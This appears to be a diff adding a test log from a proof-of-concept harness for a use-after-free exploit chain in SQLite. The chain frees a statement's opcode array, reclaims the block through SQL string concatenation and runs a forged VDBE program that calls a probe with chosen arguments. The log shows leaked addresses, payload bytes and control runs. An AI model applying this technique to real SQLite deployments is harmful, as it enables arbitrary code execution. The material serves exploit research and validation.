@@ -1,0 +1,83 @@
+== 0. build (WORK=/tmp/arbwrite-xz/work)
+  build rc=0 : built in /tmp/arbwrite-xz/work: sqlite3_354 sim_arb
+== 1. replay (tools/check.py)
+== 1. xztest : XZone model free() semantics (raw allocator)
+  ok   alloc(2400) is an XZone record: block=2560 alive=1
+  ok   after free: record known, alive=0
+  ok   next same-class alloc returns the SAME pointer (LIFO freelist)
+  ok   double free: model prints 'bad free' and does not push twice (reuse still same)
+  ok   interior pointer free -> 'bad free'
+== 2. leak : deterministic addresses (fixed arena base, -no-pie)
+   AOPINFO known_in_xzone=1 req=2400 block=2560 alive=1 lookaside_sz=1200
+   LEAK db=0x600000004000 db_aux=0x600000004380 fake_db=0x5303c0 probe=0x41e7de v_aop=0x600000060000 v_nop=35 v_nopalloc=60 v_nmem=31 s0_aop=0x7cad6e0147f0 s0_nop=8 s0_nopalloc=30 blob_n=2300 ns=1
+  ok   leak rc=0
+  ok   V's aOp is in the XZone model: known_in_xzone=1 block=2560 req=2400 alive=1
+  ok   dbAux lookaside sz=1200 (two-size default) and S's own aOp stays in lookaside (nOpAlloc=30)
+  ok   V has 35 ops, aOp grown 25->50 slots (2400 o, class 2560)
+  ok   addresses are in the fixed arena 0x600000000000.. (db1, aOp)
+  ok   aOp is a live XZone block of class 2560
+== 3. main : corrupted aColName Mem -> free(V->aOp) -> SQL concat realloc -> forged program
+   ATK db=0x600000004000 db_aux=0x600000004380 v_aop=0x600000060000 v_nop=35 v_nopalloc=60 v_nmem=31 s0_aop=0x7d82716147f0 s0_nop=8 ns=1
+   VACUUM rc=19 extended=19 err=FTS_SURVIVED
+   STEP_S i=0 rc=100 buf=0x600000060000 len=2300 match_v_aop=1
+   AOP_HEAD 48 00 00 00 42 41 00 00
+   STEP_V rc=101 col0=-1 probe_calls=1 a0=0x4142 a1=0x4344 a2=0x4546 ctx=0x600000060100 match_at=0
+   ARB_END probe_calls=1 match_at=0
+   stderr(NB_ARB_PROBE): NB_ARB_PROBE call=1 ctx=0x600000060100 argc=3 a0=0x4142 a1=0x4344 a2=0x4546
+  ok   attack rc=0
+  ok   same addresses in the attack run as in leak (db, v_aop)
+  ok   VACUUM rc=19 err=FTS_SURVIVED (trigger p2 RAISE, normal in this chain)
+  ok   S's SQL result buffer (step rc=100, len=2300) IS the freed V->aOp block (match_v_aop=1)
+  ok   forged slot 0 head is Integer 0x4142 (48 00 00 00 42 41 00 00)
+  ok   STEP_V rc=101 (SQLITE_DONE), probe_calls=1, args 0x4142/0x4344/0x4546, ctx=aop+0x100
+  ok   NB_ARB_PROBE printed by the forged FuncDef.xSFunc (1 call, 3 args)
+  ok   ARB_END probe_calls=1 match_at=0
+  ok   no XZone 'bad free' during the chain (clean free path)
+  ok   no SIM_FAULT
+== 4. main2 : determinism (second fresh run)
+  ok   second run rc=0 and identical lines (ATK/VACUUM/STEP_S/AOP_HEAD/STEP_V/ARB_END)
+== 5. nofree : control payload flags=0 (no MEM_Null free path)
+   ATK db=0x600000004000 db_aux=0x600000004380 v_aop=0x600000060000 v_nop=35 v_nopalloc=60 v_nmem=31 s0_aop=0x7670e64147f0 s0_nop=8 ns=1
+   VACUUM rc=19 extended=19 err=FTS_SURVIVED
+   STEP_S i=0 rc=100 buf=0x600000061400 len=2300 match_v_aop=0
+   STEP_V rc=100 col0=1 probe_calls=0 a0=0x0 a1=0x0 a2=0x0 ctx=(nil) match_at=-1
+   ARB_END probe_calls=0 match_at=-1
+  ok   nofree: VACUUM rc=19 FTS_SURVIVED
+  ok   nofree: S's buffer does NOT match V->aOp (match_v_aop=0)
+  ok   nofree: V runs its original program: rc=100 col0=1, probe_calls=0
+  ok   nofree: no NB_ARB_PROBE, ARB_END probe_calls=0, no bad free
+== 6. fakedb : Mem.db = zeroed 4096-byte buffer (no real sqlite3* needed in the model)
+   ATK db=0x600000004000 db_aux=0x600000004380 v_aop=0x600000060000 v_nop=35 v_nopalloc=60 v_nmem=31 s0_aop=0x72472de147f0 s0_nop=8 ns=1
+   VACUUM rc=19 extended=19 err=FTS_SURVIVED
+   STEP_S i=0 rc=100 buf=0x600000060000 len=2300 match_v_aop=1
+   AOP_HEAD 48 00 00 00 42 41 00 00
+   STEP_V rc=101 col0=-1 probe_calls=1 a0=0x4142 a1=0x4344 a2=0x4546 ctx=0x600000060100 match_at=0
+   ARB_END probe_calls=1 match_at=0
+   stderr bad_free=0 probe=NB_ARB_PROBE call=1 ctx=0x600000060100 argc=3 a0=0x4142 a1=0x4344 a2=0x4546
+  ok   fakedb: rc=0, no crash
+  ok   fakedb: buffer reuse still happens (match_v_aop=1)
+  ok   fakedb: forged program runs (probe_calls=1, args 0x4142/0x4344/0x4546)
+== 7. result : forged program Integer 0x777 / ResultRow / Halt (value read via public API)
+   ATK db=0x600000004000 db_aux=0x600000004380 v_aop=0x600000060000 v_nop=35 v_nopalloc=60 v_nmem=31 s0_aop=0x77e0bd8147f0 s0_nop=8 ns=1
+   VACUUM rc=19 extended=19 err=FTS_SURVIVED
+   STEP_S i=0 rc=100 buf=0x600000060000 len=2300 match_v_aop=1
+   AOP_HEAD 48 00 00 00 77 07 00 00
+   STEP_V rc=100 col0=1911 probe_calls=0 a0=0x0 a1=0x0 a2=0x0 ctx=(nil) match_at=0
+   ARB_END probe_calls=0 match_at=0
+  ok   result: rc=0, no bad free, no fault
+  ok   result: forged slot 0 head Integer 0x777 (48 00 00 00 77 07 00 00)
+  ok   result: sqlite3_step(V) rc=100 (SQLITE_ROW), sqlite3_column_int64(V,0)=0x777 (1911), no probe
+  ok   result: ARB_END probe_calls=0
+== 8. trace : XZone log of the free and of the SQL reallocation (NB_LOG=1 NB_LOG_MIN=2000 NB_REPORT=1)
+   XZALLOC seq=136026 op=F ptr=0x600000060000 binblk=2560 zone=tiny chunk=18 bidx=0 req=2400 block=2560 alive=0
+   XZALLOC seq=136273 op=F ptr=0x600000060000 binblk=2560 zone=tiny chunk=18 bidx=0 req=2304 block=2560 alive=0
+   XZALLOC seq=136272 op=M ptr=0x600000060000 binblk=2560 zone=tiny chunk=18 bidx=0 req=2304 block=2560 alive=1
+   XZOVERFLOW rowid=57 out.p=0x6000004c7e00 out.n=549 nSpace=512 block=512 zone=tiny chunk=176 bidx=31 len=20 write_end=569 beyond_block=57 src_head=2600000000060000600000000000000000000000
+   XZARENA tag=overflow end=0x6000004c8000 == chunk=177 binblk=640 size=16384 slot0_seq=119816 slot0_req=560 slot0_alive=1
+  ok   trace: attack still succeeds (match_v_aop=1, probe_calls=1)
+  ok   trace: XZone free op=F on the victim pointer (alive=0) at rollback
+  ok   trace: XZone alloc op=M same pointer req=2304 (SQL OP_Concat output) alive=1
+  ok   trace: overflow report beyond_block=57
+== done: 37 ok, 0 FAIL
+== done: ALL OK
+EXIT=0
